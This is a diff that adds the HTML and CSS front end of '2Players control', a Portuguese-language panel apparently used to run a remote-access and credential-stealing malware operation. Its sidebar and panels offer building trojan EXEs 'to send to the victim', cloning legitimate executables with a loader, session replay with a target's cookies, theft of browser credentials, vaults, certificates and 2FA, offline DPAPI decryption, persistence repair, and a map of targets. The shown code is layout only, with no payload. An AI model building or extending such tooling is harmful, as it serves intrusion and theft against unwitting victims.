@@ -1,0 +1,3984 @@
+﻿<!doctype html>
+<html lang="pt-BR">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>2Players</title>
+<style>
+:root{
+  color-scheme:dark;
+  --bg:#070a10; --glass:rgba(255,255,255,.045); --glass-2:rgba(255,255,255,.075);
+  --stroke:rgba(255,255,255,.09); --stroke-2:rgba(255,255,255,.17);
+  --text:#eaf0f8; --muted:#8b97ab; --dim:#5d6779;
+  --blue:#3b82f6; --blue-2:#60a5fa; --blue-soft:rgba(59,130,246,.16);
+  --ok:#34d399; --warn:#fbbf24; --bad:#f87171; --r:16px;
+}
+*{box-sizing:border-box}
+html,body{height:100%}
+body{
+  margin:0;color:var(--text);font:13.5px/1.5 system-ui,"Segoe UI",Inter,Roboto,sans-serif;
+  background:
+    radial-gradient(900px 520px at 8% -8%, rgba(59,130,246,.20), transparent 62%),
+    radial-gradient(760px 480px at 92% 4%, rgba(37,99,235,.14), transparent 60%),
+    var(--bg);
+  -webkit-font-smoothing:antialiased;overflow:hidden;
+}
+body::before{
+  content:"";position:fixed;inset:0;pointer-events:none;z-index:0;
+  background-image:linear-gradient(rgba(255,255,255,.022) 1px,transparent 1px),
+                   linear-gradient(90deg,rgba(255,255,255,.022) 1px,transparent 1px);
+  background-size:56px 56px;mask-image:radial-gradient(circle at 50% 30%,#000,transparent 78%);
+}
+.mono{font-family:ui-monospace,"Cascadia Mono",Consolas,monospace}
+button,a.btn{font:inherit}
+::selection{background:rgba(59,130,246,.35)}
+
+.app{position:relative;z-index:1;display:grid;grid-template-columns:214px 1fr;height:100vh}
+/* ---------------- sidebar ---------------- */
+.side{
+  padding:18px 12px;display:flex;flex-direction:column;gap:6px;height:100%;
+  background:linear-gradient(180deg,rgba(255,255,255,.055),rgba(255,255,255,.02));
+  border-right:1px solid var(--stroke);backdrop-filter:blur(22px) saturate(150%);
+}
+.brand{display:flex;align-items:center;gap:10px;padding:4px 8px 16px}
+.mark{width:30px;height:30px;border-radius:9px;flex:none;display:grid;place-items:center;
+  background:linear-gradient(145deg,var(--blue-2),var(--blue) 55%,#1d4ed8);
+  box-shadow:0 6px 20px rgba(59,130,246,.45),inset 0 1px 0 rgba(255,255,255,.35);
+  font-weight:800;font-size:12px;color:#fff}
+.brand b{font-size:14.5px}
+.brand span{display:block;font-size:10px;color:var(--dim);letter-spacing:.16em;text-transform:uppercase}
+.nav{display:flex;flex-direction:column;gap:4px}
+.nav-group{padding:10px 11px 3px;font-size:9.5px;font-weight:700;letter-spacing:.16em;text-transform:uppercase;color:#586579}
+.role-chip{margin:-8px 8px 8px;padding:5px 9px;border:1px solid var(--stroke);border-radius:8px;font-size:10px;
+  letter-spacing:.12em;text-transform:uppercase;color:var(--muted);background:var(--glass);display:none}
+.role-chip.on{display:block}
+.role-chip.dono{color:#f9d38b;border-color:rgba(245,158,11,.35);background:rgba(245,158,11,.09)}
+.role-chip.cliente{color:#9ed2ff;border-color:rgba(59,130,246,.3);background:rgba(59,130,246,.08)}
+.nav button{display:flex;align-items:center;gap:10px;width:100%;padding:9px 11px;border-radius:10px;
+  border:1px solid transparent;background:transparent;color:var(--muted);cursor:pointer;text-align:left;font-size:13px;transition:.15s}
+.nav button:hover{color:var(--text);background:var(--glass)}
+.side-actions{display:flex;flex-direction:column;gap:5px;margin-top:10px;padding-top:10px;border-top:1px solid var(--stroke)}
+.side-actions .iconbtn{width:100%;justify-content:flex-start}
+.nav button.on{color:#fff;background:linear-gradient(180deg,rgba(59,130,246,.28),rgba(59,130,246,.14));
+  border-color:rgba(96,165,250,.35);box-shadow:inset 0 1px 0 rgba(255,255,255,.12)}
+.side-foot{margin-top:auto;display:flex;flex-direction:column;gap:7px;padding-top:10px;border-top:1px solid var(--stroke)}
+.sync{display:flex;align-items:center;gap:8px;font-size:11px;color:var(--dim);padding:7px 9px;border-radius:9px;background:var(--glass)}
+.sync i{width:6px;height:6px;border-radius:50%;background:var(--dim);display:block}
+.sync.on i{background:var(--ok);box-shadow:0 0 8px rgba(52,211,153,.8)}
+.sync.off i{background:var(--warn);box-shadow:0 0 8px rgba(251,191,36,.7)}
+
+/* ---------------- topo ---------------- */
+.main{min-width:0;display:flex;flex-direction:column;height:100%}
+.top{display:flex;align-items:center;gap:10px;padding:12px 18px;border-bottom:1px solid var(--stroke);
+  background:rgba(7,10,16,.62);backdrop-filter:blur(20px) saturate(150%);flex:none}
+.top h1{margin:0;font-size:15px;font-weight:600}
+.spacer{flex:1}
+.search{display:flex;align-items:center;gap:8px;padding:7px 11px;border-radius:10px;border:1px solid var(--stroke);
+  background:var(--glass);min-width:200px}
+.search input{border:0;background:transparent;color:var(--text);outline:none;font:inherit;width:100%;font-size:12.5px}
+.search input::placeholder{color:var(--dim)}
+.pill{display:inline-flex;align-items:center;gap:6px;padding:6px 11px;border-radius:999px;border:1px solid var(--stroke);
+  background:var(--glass);font-size:11.5px;color:var(--muted);white-space:nowrap}
+.pill b{color:var(--text)}
+.pill.live{border-color:rgba(52,211,153,.35);background:rgba(52,211,153,.10);color:#b8f5dc}
+.iconbtn{border:1px solid var(--stroke);background:var(--glass);color:var(--text);border-radius:9px;padding:7px 11px;
+  cursor:pointer;font-size:12px;transition:.15s;text-decoration:none;display:inline-flex;align-items:center;gap:6px}
+.iconbtn:hover{border-color:var(--stroke-2);background:var(--glass-2)}
+.iconbtn.primary{background:linear-gradient(180deg,var(--blue-2),var(--blue));border-color:transparent;color:#fff;font-weight:600}
+.iconbtn.danger:hover{border-color:rgba(248,113,113,.5);color:#ffc9c9}
+
+/* ---------------- tabela ---------------- */
+.content{flex:1;min-height:0;padding:14px 18px 18px;display:flex;flex-direction:column;gap:12px}
+.panel{border:1px solid var(--stroke);border-radius:var(--r);overflow:hidden;min-height:0;flex:1;display:flex;flex-direction:column;
+  background:linear-gradient(165deg,rgba(255,255,255,.06),rgba(255,255,255,.022));
+  backdrop-filter:blur(22px) saturate(150%);box-shadow:0 18px 45px rgba(0,0,0,.35),inset 0 1px 0 rgba(255,255,255,.07)}
+.panel>header{display:flex;align-items:center;gap:10px;padding:11px 14px;border-bottom:1px solid var(--stroke);flex:none}
+.panel>header h2{margin:0;font-size:11px;letter-spacing:.15em;text-transform:uppercase;color:var(--muted);font-weight:600}
+.panel>header .right{margin-left:auto;display:flex;gap:7px;align-items:center}
+.scroll{overflow:auto;flex:1;min-height:0}
+table{width:100%;border-collapse:collapse;font-size:12.5px}
+thead th{position:sticky;top:0;z-index:3;text-align:left;padding:8px 10px;white-space:nowrap;font-size:10px;
+  letter-spacing:.12em;text-transform:uppercase;color:#93a1b8;font-weight:600;
+  background:rgba(12,17,26,.95);backdrop-filter:blur(10px);border-bottom:1px solid var(--stroke)}
+tbody td{padding:6px 10px;border-bottom:1px solid rgba(255,255,255,.045);white-space:nowrap;vertical-align:middle;height:46px}
+tbody tr{cursor:default}
+tbody tr:hover td{background:rgba(59,130,246,.08)}
+tbody tr.sel td{background:rgba(59,130,246,.16)}
+tbody tr.sel td:first-child{box-shadow:inset 3px 0 0 var(--blue-2)}
+.thumb{width:66px;height:38px;object-fit:cover;border-radius:6px;border:1px solid var(--stroke-2);background:#05070c;display:block}
+.thumb.vazia{border-style:dashed;background:linear-gradient(135deg,rgba(255,255,255,.05),rgba(255,255,255,.015))}
+.dot{display:inline-block;width:7px;height:7px;border-radius:50%;background:var(--dim);margin-right:6px;vertical-align:middle}
+.dot.on{background:var(--ok);box-shadow:0 0 8px rgba(52,211,153,.9)}
+.dim{color:var(--dim)}
+.empty{padding:40px 20px;text-align:center;color:var(--dim);font-size:13px;line-height:1.9}
+
+/* ---------------- menu de contexto ---------------- */
+.ctx{position:fixed;z-index:200;min-width:212px;padding:6px;border-radius:12px;display:none;
+  background:linear-gradient(165deg,rgba(28,35,48,.98),rgba(15,20,29,.99));
+  border:1px solid var(--stroke-2);backdrop-filter:blur(26px) saturate(160%);
+  box-shadow:0 24px 60px rgba(0,0,0,.65),inset 0 1px 0 rgba(255,255,255,.08)}
+.ctx.on{display:block;animation:pop .12s ease-out}
+@keyframes pop{from{opacity:0;transform:scale(.97) translateY(-4px)}to{opacity:1;transform:none}}
+.ctx .head{padding:7px 10px 8px;font-size:10.5px;letter-spacing:.12em;text-transform:uppercase;color:var(--dim);
+  border-bottom:1px solid var(--stroke);margin-bottom:5px;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.ctx button{display:flex;align-items:center;gap:10px;width:100%;padding:8px 10px;border:0;background:transparent;
+  color:var(--text);border-radius:8px;cursor:pointer;font-size:12.5px;text-align:left}
+.ctx button:hover{background:rgba(59,130,246,.20)}
+.ctx button .k{width:16px;text-align:center;opacity:.85;font-size:12px}
+.ctx .sep{height:1px;background:var(--stroke);margin:5px 4px}
+.ctx button.danger:hover{background:rgba(248,113,113,.18);color:#ffd0d0}
+
+/* lixeira da linha */
+.trash{
+  border:0;background:transparent;cursor:pointer;font-size:13px;line-height:1;
+  opacity:.32;filter:grayscale(1);transition:.15s;padding:5px 6px;border-radius:6px;
+}
+tr:hover .trash{opacity:.85}
+.trash:hover{opacity:1;filter:none;background:rgba(248,113,113,.18);transform:scale(1.12)}
+.rowmenu{
+  border:0;background:transparent;cursor:pointer;font-size:16px;line-height:1;color:#93c5fd;
+  opacity:.45;transition:.15s;padding:4px 6px;border-radius:6px;
+}
+tr:hover .rowmenu{opacity:.95}
+.rowmenu:hover{opacity:1;background:rgba(59,130,246,.2);transform:scale(1.1)}
+
+/* ---------------- dashboard ---------------- */
+#dash{align-items:flex-start}
+#cardAtividade{max-width:430px}
+.dashcard{transition:background .12s,border-color .12s,transform .12s}
+.dashcard[data-filtro]:hover{border-color:rgba(96,165,250,.55);transform:translateY(-1px)}
+.dashcard .valor{font-variant-numeric:tabular-nums}
+#dashSpark{display:flex;align-items:flex-end;gap:3px;height:36px;margin-top:5px}
+#dashSpark i{flex:1;min-height:3px;border-radius:3px 3px 0 0;
+  background:linear-gradient(180deg,rgba(96,165,250,.9),rgba(96,165,250,.18));transition:height .25s}
+#dashSpark i.zero{background:rgba(255,255,255,.10)}
+#dashSpark i.hoje{background:linear-gradient(180deg,rgba(52,211,153,.95),rgba(52,211,153,.18))}
+.spark-legenda{display:flex;justify-content:space-between;font-size:9.5px;color:var(--dim);margin-top:2px}
+#paisMenu{position:fixed;z-index:260;display:none;min-width:200px;max-height:300px;overflow:auto;padding:5px;
+  background:linear-gradient(165deg,rgba(23,29,41,.98),rgba(12,16,23,.99));
+  border:1px solid var(--stroke-2);border-radius:10px;box-shadow:0 20px 50px rgba(0,0,0,.65)}
+#paisMenu.on{display:block}
+#paisMenu button{display:flex;width:100%;gap:8px;align-items:center;border:0;background:transparent;color:#cdd8e8;
+  font-size:12px;padding:6px 8px;border-radius:7px;cursor:pointer;text-align:left}
+#paisMenu button:hover{background:rgba(255,255,255,.08)}
+#paisMenu button .n{margin-left:auto;color:var(--dim);font-variant-numeric:tabular-nums}
+#filtroPais{display:none;align-items:center;gap:6px;margin:6px 12px;padding:3px 9px;border-radius:999px;
+  background:rgba(96,165,250,.14);border:1px solid rgba(96,165,250,.4);font-size:11px;color:#bcd4f5;width:max-content}
+#filtroPais button{border:0;background:transparent;color:#bcd4f5;cursor:pointer;font-size:12px;line-height:1}
+
+/* ---------------- modais ---------------- */
+.sheet{position:fixed;inset:0;z-index:300;display:none;place-items:center;padding:24px;
+  background:rgba(3,5,9,.72);backdrop-filter:blur(6px)}
+.sheet.on{display:grid}
+.win{width:min(1180px,96vw);max-height:94vh;display:flex;flex-direction:column;border-radius:16px;overflow:hidden;
+  background:linear-gradient(165deg,rgba(23,29,41,.97),rgba(12,16,23,.98));
+  border:1px solid var(--stroke-2);box-shadow:0 40px 100px rgba(0,0,0,.7),inset 0 1px 0 rgba(255,255,255,.08)}
+.win>header{display:flex;align-items:center;gap:10px;padding:11px 14px;border-bottom:1px solid var(--stroke);flex:none}
+.win>header b{font-size:13px}
+.win>header .tag{font-size:11px;color:var(--dim)}
+.win>header .right{margin-left:auto;display:flex;gap:7px;align-items:center}
+.win .stage{flex:1;min-height:0;display:grid;place-items:center;background:#04060a;position:relative;overflow:auto}
+.win .stage img{max-width:100%;max-height:78vh;display:block;outline:none;cursor:crosshair}
+.win .stage img:focus{box-shadow:0 0 0 2px rgba(96,165,250,.7)}
+.win .bar{padding:9px 14px;border-top:1px solid var(--stroke);display:flex;gap:10px;align-items:center;font-size:11.5px;color:var(--dim)}
+.win .bar .spacer{flex:1}
+input[type=range]{width:110px;accent-color:var(--blue-2)}
+
+/* ---------------- arquivos ---------------- */
+.fm{display:grid;grid-template-columns:1fr;min-height:0;flex:1}
+.fm .crumb{display:flex;gap:8px;align-items:center;padding:9px 14px;border-bottom:1px solid var(--stroke);
+  font:11.5px ui-monospace,Consolas,monospace;color:var(--muted)}
+.fm .list{overflow:auto;min-height:0}
+.fm table{font-size:12px}
+.fm .fname{cursor:pointer;color:#a8c8f5}
+.fm .fname:hover{text-decoration:underline}
+.fm .fsize{color:var(--dim);text-align:right;font-family:ui-monospace,Consolas,monospace}
+.fm .row-actions{opacity:0;transition:.12s}
+.fm tr:hover .row-actions{opacity:1}
+
+/* ---------------- diversos ---------------- */
+.toasts{position:fixed;right:18px;bottom:18px;z-index:400;display:flex;flex-direction:column;gap:8px;pointer-events:none}
+.toast{padding:10px 14px;border-radius:10px;font-size:12.5px;max-width:340px;
+  background:linear-gradient(165deg,rgba(28,35,48,.98),rgba(15,20,29,.99));
+  border:1px solid var(--stroke-2);box-shadow:0 16px 40px rgba(0,0,0,.55);animation:pop .15s}
+.toast.ok{border-color:rgba(52,211,153,.4)}
+.toast.err{border-color:rgba(248,113,113,.4)}
+.kv{display:grid;grid-template-columns:120px 1fr;gap:5px 12px;font-size:12px}
+.kv div:nth-child(odd){color:var(--dim)}
+pre.log{margin:0;padding:12px 14px;font:11.5px/1.6 ui-monospace,Consolas,monospace;color:#b7c3d6;max-height:52vh;overflow:auto;white-space:pre-wrap}
+.hidden{display:none!important}
+textarea{width:100%;background:rgba(3,5,9,.7);color:#dfe6f1;border:1px solid var(--stroke);border-radius:9px;
+  padding:11px;font:12.5px/1.5 ui-monospace,Consolas,monospace;outline:none;resize:vertical}
+textarea:focus{border-color:rgba(96,165,250,.7)}
+/* Modo TV: bolha que pulsa quando um alvo novo entra no mapa. */
+@keyframes tvPulso { 0% { opacity: 1; r: 6 } 100% { opacity: 0; r: 40 } }
+.tv-pulso { animation: tvPulso 1.8s ease-out 3; }
+</style>
+<link rel="icon" href="/logo.png">
+<style id="glass-v2">
+:root{
+  --bg:#05070d; --glass:rgba(17,26,42,.52); --glass-2:rgba(255,255,255,.085);
+  --stroke:rgba(148,163,184,.15); --stroke-2:rgba(148,163,184,.30);
+  --text:#eef4ff; --muted:#95a6bd; --dim:#64738a;
+  --blue:#3b82f6; --blue-2:#67c7ff; --blue-soft:rgba(59,130,246,.16);
+  --r:22px; --mx:50vw; --my:50vh;
+}
+body{
+  background:
+    radial-gradient(1100px 760px at 4% -8%,rgba(37,99,235,.26),transparent 62%),
+    radial-gradient(900px 680px at 98% 2%,rgba(14,165,233,.16),transparent 64%),
+    radial-gradient(800px 700px at 50% 112%,rgba(99,102,241,.10),transparent 68%),
+    #05070d;
+}
+body::before{opacity:.72;background-size:64px 64px}
+body::after{
+  content:"";position:fixed;inset:0;z-index:0;pointer-events:none;
+  background:radial-gradient(620px circle at var(--mx) var(--my),rgba(96,165,250,.12),transparent 56%);
+  transition:background .12s linear;
+}
+.app{grid-template-columns:226px 1fr}
+.side{
+  padding:20px 14px;gap:7px;
+  background:linear-gradient(180deg,rgba(17,26,42,.78),rgba(7,12,22,.56));
+  border-right:1px solid rgba(148,163,184,.13);backdrop-filter:blur(30px) saturate(165%);
+  box-shadow:18px 0 58px rgba(0,0,0,.22);
+}
+.brand{padding:8px 10px 20px;gap:12px}
+.brand-logo{width:42px;height:42px;object-fit:contain;flex:none;animation:v2Float 7s ease-in-out infinite}
+@keyframes v2Float{0%,100%{transform:translateY(0)}50%{transform:translateY(-2px)}}
+.brand b{font-size:15.5px;background:linear-gradient(90deg,#fff,#d9edff 60%,#7dd3fc);-webkit-background-clip:text;background-clip:text;color:transparent}
+.brand span{color:#6f8096;letter-spacing:.19em}
+.nav button{border-radius:12px;padding:10px 12px;position:relative;transition:transform .18s,background .18s,color .18s,border-color .18s,box-shadow .18s}
+.nav button:hover{color:#f3f8ff;background:linear-gradient(90deg,rgba(96,165,250,.13),rgba(96,165,250,.04));transform:translateX(2px)}
+.nav button.on{
+  color:#fff;background:linear-gradient(135deg,rgba(56,189,248,.25),rgba(59,130,246,.16));
+  border-color:rgba(125,211,252,.30);box-shadow:0 10px 26px rgba(37,99,235,.18),inset 0 1px 0 rgba(255,255,255,.15);
+}
+.nav button.on::before{content:"";position:absolute;left:-1px;top:9px;bottom:9px;width:3px;border-radius:0 4px 4px 0;background:linear-gradient(180deg,#7dd3fc,#3b82f6);box-shadow:0 0 14px rgba(96,165,250,.9)}
+.side-actions .iconbtn{width:100%;justify-content:flex-start}
+.role-chip{border-radius:10px;background:rgba(255,255,255,.04)}
+.top{
+  margin:14px 18px 0;padding:12px 16px;border:1px solid rgba(148,163,184,.14);border-radius:18px;
+  background:linear-gradient(135deg,rgba(17,27,44,.70),rgba(8,13,23,.58));
+  backdrop-filter:blur(28px) saturate(160%);
+  box-shadow:0 16px 44px rgba(0,0,0,.28),inset 0 1px 0 rgba(255,255,255,.10);
+}
+.top h1{font-size:15.5px;letter-spacing:.01em}
+.search{border-radius:13px;background:rgba(3,7,14,.55);border-color:rgba(148,163,184,.15);transition:border-color .18s,box-shadow .18s,background .18s}
+.search:focus-within{border-color:rgba(96,165,250,.65);box-shadow:0 0 0 3px rgba(59,130,246,.13);background:rgba(3,7,14,.72)}
+.pill{border-radius:999px;background:rgba(17,26,42,.55);border-color:rgba(148,163,184,.15)}
+.pill.live{box-shadow:0 0 0 1px rgba(52,211,153,.10),0 0 22px rgba(52,211,153,.12)}
+.iconbtn{border-radius:12px;background:rgba(255,255,255,.045);border-color:rgba(148,163,184,.16);transition:transform .18s,background .18s,border-color .18s,box-shadow .18s}
+.iconbtn:hover{transform:translateY(-1px);background:rgba(255,255,255,.085);border-color:rgba(148,163,184,.30);box-shadow:0 8px 22px rgba(0,0,0,.22)}
+.iconbtn.primary{background:linear-gradient(135deg,#38bdf8 0%,#3b82f6 54%,#2563eb 100%);box-shadow:0 10px 24px rgba(37,99,235,.32),inset 0 1px 0 rgba(255,255,255,.28)}
+.iconbtn.primary:hover{box-shadow:0 14px 30px rgba(37,99,235,.42),inset 0 1px 0 rgba(255,255,255,.34)}
+.content{padding:14px 18px 18px;gap:14px}
+.panel{
+  border-radius:var(--r);border-color:rgba(148,163,184,.14);
+  background:linear-gradient(155deg,rgba(18,28,46,.68),rgba(7,12,22,.52));
+  backdrop-filter:blur(30px) saturate(160%);
+  box-shadow:0 22px 58px rgba(0,0,0,.36),inset 0 1px 0 rgba(255,255,255,.11);
+  transition:border-color .2s,box-shadow .2s;
+  animation:v2In .42s cubic-bezier(.2,.8,.2,1);
+}
+@keyframes v2In{from{opacity:0;transform:translateY(8px)}to{opacity:1;transform:none}}
+.panel:hover{border-color:rgba(148,163,184,.22);box-shadow:0 24px 64px rgba(0,0,0,.40),inset 0 1px 0 rgba(255,255,255,.13)}
+.panel>header{padding:12px 16px;background:linear-gradient(90deg,rgba(96,165,250,.075),rgba(96,165,250,0) 55%)}
+.panel>header h2{color:#9fb0c8;letter-spacing:.17em}
+thead th{background:rgba(7,12,21,.73);color:#93a6c0;border-bottom-color:rgba(148,163,184,.14)}
+tbody td{height:48px;border-bottom-color:rgba(148,163,184,.075)}
+tbody tr:hover td{background:rgba(96,165,250,.075)}
+tbody tr.sel td{background:rgba(59,130,246,.14)}
+.sheet{background:rgba(2,5,11,.68);backdrop-filter:blur(12px)}
+.win{border-radius:24px;background:linear-gradient(155deg,rgba(19,29,47,.93),rgba(7,12,21,.94));border-color:rgba(148,163,184,.20);
+  box-shadow:0 40px 120px rgba(0,0,0,.72),inset 0 1px 0 rgba(255,255,255,.12)}
+.ctx{border-radius:15px;background:linear-gradient(160deg,rgba(22,32,50,.96),rgba(8,13,22,.97));border-color:rgba(148,163,184,.22)}
+.toast{border-radius:14px;background:linear-gradient(160deg,rgba(22,32,50,.95),rgba(8,13,22,.96))}
+.dashcard{border-radius:18px;background:rgba(17,26,42,.48);border:1px solid rgba(148,163,184,.14);transition:transform .18s,border-color .18s,box-shadow .18s}
+.dashcard:hover{transform:translateY(-2px);border-color:rgba(96,165,250,.36);box-shadow:0 16px 36px rgba(0,0,0,.26)}
+*{scrollbar-width:thin;scrollbar-color:rgba(96,165,250,.32) transparent}
+::-webkit-scrollbar{width:9px;height:9px}
+::-webkit-scrollbar-thumb{background:rgba(96,165,250,.26);border:2px solid transparent;background-clip:padding-box;border-radius:999px}
+::-webkit-scrollbar-thumb:hover{background:rgba(96,165,250,.46);background-clip:padding-box}
+@media (max-width:920px){
+  .app{grid-template-columns:186px 1fr}
+  .top{margin:10px 10px 0;padding:10px}
+  .content{padding:10px}
+}
+</style>
+</head>
+<body>
+
+<div class="app">
+  <aside class="side">
+    <div class="brand"><img class="brand-logo" src="/logo.png" alt="2PLAYERS"><div><b>2Players</b><span>control</span></div></div>
+    <div class="role-chip" id="roleBadge">â€¦</div>
+    <nav class="nav">
+      <div class="nav-group">OperaÃ§Ã£o</div>
+      <button data-tab="machines" class="on"><span>&#128421;</span> Maquinas</button>
+      <button data-tab="opens"><span>&#128275;</span> Aberturas</button>
+      <button data-tab="arsenal"><span>&#129520;</span> Arsenal</button>
+      <div class="nav-group">AnÃ¡lise</div>
+      <button data-tab="events"><span>&#9200;</span> Timeline</button>
+      <button data-tab="mitre"><span>&#9878;</span> MITRE</button>
+      <button data-tab="frota"><span>&#9881;</span> Frota</button>
+      <div class="nav-group" id="ownerGroup" style="display:none">AdministraÃ§Ã£o</div>
+      <button data-tab="owner" id="navOwner" style="display:none"><span>&#128081;</span> Dono</button>
+    </nav>
+    <div class="side-actions">
+      <button class="iconbtn" id="navBuild" title="Gerar o EXE deste login para enviar Ã  vÃ­tima" style="display:none">Gerar EXE</button>
+      <button class="iconbtn" id="navClone" title="CLONAR: enviar um EXE original e gerar o mesmo com o loader" style="display:none">CLONAR EXE</button>
+      <button class="iconbtn" id="navReplay" title="Session Replay: abrir site autenticado com cookies do alvo" style="display:none">SESSION REPLAY</button>
+      <button class="iconbtn" id="navCreds" title="Credenciais: ABE v20, cofres, certificados/PFX, cloud e 2FA" style="display:none">CREDENCIAIS</button>
+      <button class="iconbtn" id="navDpapi" title="DPAPI offline: decriptar masterkey/blob com senha e SID" style="display:none">DPAPI OFFLINE</button>
+      <button class="iconbtn" id="navBackup" title="Baixar backup das vÃ­timas">Backup vÃ­timas</button>
+      <button class="iconbtn" id="navRestore" title="Restaurar vÃ­timas apagadas do backup">Restaurar vÃ­timas</button>
+      <button class="iconbtn" id="navSessions" title="SessÃµes ativas e revogar as outras">SessÃµes</button>
+    </div>
+    <div class="side-foot">
+      <div class="sync" id="syncBox"><i></i><span id="syncText">nuvem</span></div>
+      <a class="iconbtn" href="/logout">Sair</a>
+    </div>
+  </aside>
+
+  <div class="main">
+    <div class="top">
+      <h1 id="pageTitle">Maquinas</h1>
+      <div class="spacer"></div>
+      <div class="search"><input id="search" placeholder="filtrar..."></div>
+      <span class="pill live" id="pillOnline"><b>0</b> online</span>
+      <span class="pill" id="pillAlertas" title="alertas das ultimas 24 h" style="display:none;cursor:pointer"><b>0</b> alertas</span>
+      <button class="iconbtn" id="btnExport">Exportar</button>
+      <button class="iconbtn" id="btnTv">Modo TV</button>
+      <button class="iconbtn" id="btnBackup" title="Baixar backup das vÃ­timas">Backup</button>
+      <button class="iconbtn" id="btnRestore" title="Restaurar vÃ­timas apagadas do backup">Restaurar</button>
+    </div>
+
+    <div class="content">
+      <section id="tab-machines" class="panel">
+        <header>
+          <h2>Clientes</h2>
+          <div class="right"><span class="dim" id="lastRefresh" style="font-size:11px"></span></div>
+        </header>
+        <div id="dash" style="display:flex;gap:8px;padding:10px 12px;flex-wrap:wrap;border-bottom:1px solid var(--line)">
+          <div class="dashcard" data-filtro="" style="cursor:pointer;padding:8px 12px;border:1px solid var(--line);border-radius:10px;min-width:92px">
+            <div style="font-size:11px;color:var(--dim)">total</div>
+            <div style="font-size:19px;font-weight:600" id="dashTotal">0</div>
+          </div>
+          <div class="dashcard" data-filtro="online" style="cursor:pointer;padding:8px 12px;border:1px solid var(--line);border-radius:10px;min-width:92px">
+            <div style="font-size:11px;color:var(--dim)">online</div>
+            <div style="font-size:19px;font-weight:600;color:#4ade80" id="dashOnline">0</div>
+          </div>
+          <div class="dashcard" data-filtro="offline" style="cursor:pointer;padding:8px 12px;border:1px solid var(--line);border-radius:10px;min-width:92px">
+            <div style="font-size:11px;color:var(--dim)">offline</div>
+            <div style="font-size:19px;font-weight:600;color:#f87171" id="dashOffline">0</div>
+          </div>
+          <div class="dashcard" id="cardPaises" title="clique para filtrar por pais"
+               style="cursor:pointer;padding:8px 12px;border:1px solid var(--line);border-radius:10px;min-width:92px">
+            <div style="font-size:11px;color:var(--dim)">paises &#9662;</div>
+            <div style="font-size:19px;font-weight:600" id="dashPaises">0</div>
+          </div>
+          <div class="dashcard" data-filtro="velho" style="cursor:pointer;padding:8px 12px;border:1px solid var(--line);border-radius:10px;min-width:92px">
+            <div style="font-size:11px;color:var(--dim)">desatualizados</div>
+            <div style="font-size:19px;font-weight:600;color:#fbbf24" id="dashVelho">0</div>
+          </div>
+          <div class="dashcard" id="cardAtividade" style="padding:8px 12px;border:1px solid var(--line);border-radius:10px;flex:1;min-width:190px">
+            <div style="display:flex;align-items:baseline;gap:8px">
+              <span style="font-size:11px;color:var(--dim)">atividade &#183; 7 dias</span>
+              <b id="dashActTotal" style="margin-left:auto;font-size:13px;font-variant-numeric:tabular-nums">0</b>
+            </div>
+            <div id="dashSpark"></div>
+            <div class="spark-legenda"><span id="sparkInicio">-6d</span><span>hoje</span></div>
+          </div>
+          <div class="dashcard" id="cardMapa" style="padding:6px 8px;border:1px solid var(--line);border-radius:10px;min-width:244px;flex:0 0 auto">
+            <div style="display:flex;align-items:baseline;gap:6px">
+              <span style="font-size:11px;color:var(--dim)">mapa de alvos</span>
+              <b id="dashMapaTotal" style="margin-left:auto;font-size:10px;color:var(--dim)">0</b>
+            </div>
+            <svg id="dashMapa" viewBox="0 0 360 140" width="228" height="89"
+                 style="display:block;border-radius:6px;background:#0b1220"></svg>
+          </div>
+          <div class="dashcard" style="padding:8px 12px;border:1px solid var(--line);border-radius:10px;min-width:104px">
+            <div style="font-size:11px;color:var(--dim)">eventos 24 h</div>
+            <div style="font-size:19px;font-weight:600;color:#93c5fd" id="dashEventos">0</div>
+            <div style="font-size:10px;color:var(--dim)" id="dashPico">pico -</div>
+          </div>
+        </div>
+        <span id="filtroPais"><span id="filtroPaisNome"></span><button id="filtroPaisOff" title="limpar filtro">&#10005;</button></span>
+        <div id="paisMenu"></div>
+        <div id="multiBar" style="display:none;gap:8px;padding:8px 12px;border-bottom:1px solid var(--line);align-items:center;flex-wrap:wrap">
+          <b id="multiCount">0</b><span class="dim">selecionado(s)</span>
+          <button class="iconbtn" data-multi="sysinfo">sysinfo</button>
+          <button class="iconbtn" data-multi="update">atualizar</button>
+          <button class="iconbtn" data-multi="clean">clean</button>
+          <button class="iconbtn" data-multi="persist_repair">reparar persistencia</button>
+          <button class="iconbtn" data-multi="">limpar selecao</button>
+        </div>
+        <div class="scroll" id="machineTableWrap">
+          <div class="empty">nenhuma maquina ainda.<br>rode o FINALIZAD0.exe no alvo â€” ele aparece aqui em ate 5 segundos.</div>
+        </div>
+      </section>
+
+      <section id="tab-opens" class="panel hidden">
+        <header><h2>Quem abriu o executavel</h2><div class="right"><span class="dim" id="opensCount" style="font-size:11px"></span></div></header>
+        <div class="scroll" id="opensWrap"><div class="empty">nada registrado ainda</div></div>
+      </section>
+
+      <section id="tab-events" class="panel hidden">
+        <header><h2>Linha do tempo</h2></header>
+        <div class="scroll" id="eventsWrap"><div class="empty">sem eventos</div></div>
+      </section>
+      <section id="tab-mitre" class="panel hidden">
+        <header>
+          <h2>RelatÃ³rio MITRE ATT&amp;CK</h2>
+          <div class="right">
+            <button class="iconbtn" id="mitreAtualizar">atualizar</button>
+            <a class="iconbtn" href="/api/mitre.html" target="_blank" rel="noopener">abrir HTML</a>
+          </div>
+        </header>
+        <div class="scroll" id="mitreWrap"><div class="empty">carregando...</div></div>
+      </section>
+      <section id="tab-frota" class="panel hidden">
+        <header>
+          <h2>Saude da frota</h2>
+          <div class="right"><button class="iconbtn" id="frotaAtualizar">atualizar</button></div>
+        </header>
+        <div class="scroll" id="frotaWrap"><div class="empty">carregando...</div></div>
+      </section>
+      <section id="tab-owner" class="panel hidden">
+        <header>
+          <h2>Dono â€” logins, HWID, EXEs e auditoria</h2>
+          <div class="right"><span class="dim" style="font-size:11px">somente login root</span></div>
+        </header>
+        <div style="flex:1;min-height:0">
+          <iframe id="ownerFrame" title="AdministraÃ§Ã£o do dono" style="width:100%;height:100%;border:0;background:#070a10"></iframe>
+        </div>
+      </section>
+      <section id="tab-arsenal" class="panel hidden">
+        <header>
+          <h2>Arsenal</h2>
+          <div class="right"><span class="dim" id="arsenalAlvo"></span></div>
+        </header>
+        <div class="scroll" style="padding:12px">
+          <div style="display:grid;grid-template-columns:repeat(auto-fit,minmax(320px,1fr));gap:12px;align-items:start">
+            <div style="border:1px solid var(--line);border-radius:12px;padding:12px">
